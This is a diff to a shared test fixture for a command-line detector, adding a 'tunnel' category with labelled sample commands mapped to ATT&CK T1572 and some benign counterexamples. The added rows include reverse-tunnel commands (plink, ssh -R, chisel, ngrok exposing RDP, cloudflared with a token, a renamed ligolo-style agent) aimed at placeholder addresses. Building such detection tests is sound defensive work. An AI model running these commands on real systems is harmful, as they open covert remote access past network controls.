@@ -1,6 +1,6 @@
 # text	expect	editions	note
 # Shared by tests/Test-TextIndicator.ps1 and tests/test-text-indicator.sh.
-# expect: credential | stager | ransomprep | exfil | hex | base64 | bareip | none. An optional
+# expect: credential | stager | ransomprep | exfil | tunnel | hex | base64 | bareip | none. An optional
 # fifth column names the ATT&CK technique(s) the Windows finding maps to. editions: both | windows (the
 # Linux edition does not look for Windows credential dumps or PowerShell stagers; it does
 # look for HackBrowserData, which runs on Linux too).
@@ -87,3 +87,15 @@ rclone version	none	both	rclone asked for its version copies nothing
 rsync -av /srv/ backup:/srv/	none	both	rsync is not rclone
 git init	none	both	a git repository is not a backup repository
 cp -r backup /mnt/usb	none	both	the word backup alone is not a restic run
+cloudflared.exe tunnel run --token eyJhIjoiMDEyMzQ1NiJ9	tunnel	both	cloudflared tunnel with a token	T1572
+C:\ProgramData\cloudflared.exe service install eyJhIjoiMDEyMzQ1NiJ9	tunnel	both	cloudflared installed as a service (The DFIR Report)	T1572
+ngrok tcp 3389	tunnel	both	ngrok exposing RDP	T1572
+plink.exe -ssh -R 4444:127.0.0.1:3389 svc@203.0.113.5 -batch	tunnel	both	plink reverse forward of RDP	T1572
+ssh -fN -R 9000:localhost:22 bot@203.0.113.7	tunnel	both	ssh reverse forward from a server	T1572
+chisel client 203.0.113.9:8080 R:socks	tunnel	both	chisel reverse SOCKS	T1572
+frpc.exe -c frpc.toml	tunnel	both	frp client with its config	T1572
+agent.exe -connect 203.0.113.4:11601 -ignore-cert	tunnel	both	ligolo-style agent, renamed	T1572
+ssh-keygen -R github.com	none	both	ssh-keygen -R removes a known host
+ssh admin@192.168.1.10	none	both	a plain ssh session
+cloudflared --version	none	both	cloudflared asked for its version
+ngrok version	none	both	ngrok asked for its version
